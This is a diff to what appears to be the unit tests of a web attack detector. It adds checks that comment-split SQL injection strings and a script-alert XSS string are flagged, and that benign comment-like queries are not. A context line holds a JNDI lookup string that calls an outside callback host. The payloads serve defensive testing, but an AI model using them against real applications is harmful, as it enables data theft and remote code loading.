@@ -2189,6 +2189,20 @@ class Evasions(unittest.TestCase):
             for q in queries:
                 self.assertIn(label, self.hits(q), q)
 
+    def test_a_comment_opened_in_one_parameter_hides_nothing_of_another(self):
+        union = "id=1+union/**/select/**/null,null"
+        for q in ("a=/*&" + union, "/*=1&" + union, "a=/*&b=/*!&" + union, "a=/*&" + union + "&z=*/",
+                  "a=x*/&" + union + "&z=/*", "a=%2F%2A&" + union, "a=/*&id=1/*x/*y*/union/*z*/select+1,2"):
+            self.assertIn("payload:sqli", self.hits(q), q)
+        self.assertIn("payload:sqli", self.hits(union, path="/item/*"))
+        self.assertIn("payload:xss", self.hits("q=/*%3Cscript%3Ealert(1)%3C/script%3E"))     # no comment to a browser
+        # nor does a payload hide by running from one parameter into the next, for an app that joins them
+        for q in ("id=1+union/*&id=*/select+null,null", "a=1+union/*&b=*/select+null,null"):
+            self.assertIn("payload:sqli", self.hits(q), q)
+        for q in ("from=/*&glob=/usr/**/lib/**&to=*/", "a=/*&q=union/**/members&b=select+*/", "a=union/*&b=select+a+seat",
+                  "css=a{/*+union+*/}&note=/*&q=select+a+colour"):
+            self.assertEqual(self.hits(q, path="/search"), [], q)
+
     def test_callback_markers_are_found_anywhere_in_the_headers(self):
         jndi = "${jndi:ldap://c9abc.oast.fun/a}"
         for name, extra in {"cookie": {"Cookie": "sid=abc123; theme=" + jndi},
